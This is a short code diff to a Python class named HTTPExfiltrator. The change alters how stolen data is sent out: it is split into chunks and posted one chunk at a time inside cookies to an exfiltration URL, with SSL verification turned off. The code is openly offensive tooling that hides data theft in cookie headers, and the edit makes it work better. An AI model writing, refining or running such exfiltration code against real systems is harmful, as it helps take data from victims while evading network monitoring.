@@ -208,11 +208,17 @@ class HTTPExfiltrator:
                 
                 for idx, chunk in enumerate(chunks):
                     try:
-                        cookies[f"exfil_{idx}"] = chunk
+                        # Send only current chunk cookie (not accumulate all prior chunks)
+                        chunk_cookies = {
+                            "session": session_id,
+                            "exfil_count": str(len(chunks)),
+                            "exfil_idx": str(idx),
+                            "exfil_data": chunk,
+                        }
                         
                         async with session.post(
                             self.exfil_url,
-                            cookies=cookies,
+                            cookies=chunk_cookies,
                             json={"status": "exfil"},
                             timeout=aiohttp.ClientTimeout(total=10),
                             ssl=False
